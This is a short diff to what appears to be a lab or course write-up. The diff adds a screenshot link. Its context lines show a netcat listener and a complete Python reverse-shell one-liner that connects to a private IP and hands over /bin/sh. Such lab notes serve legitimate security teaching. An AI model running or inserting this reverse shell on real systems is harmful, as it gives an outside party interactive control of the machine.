@@ -121,6 +121,7 @@ nc -nlvp 4449
 // Terminal Window 1
 python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.106",4449));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 ```
+<img width="1106" alt="Deliverable 4" src="https://user-images.githubusercontent.com/60114072/200428905-03f5e04c-0152-45a5-873f-e02273cbf64e.png">
 
 ## Reflection:
 
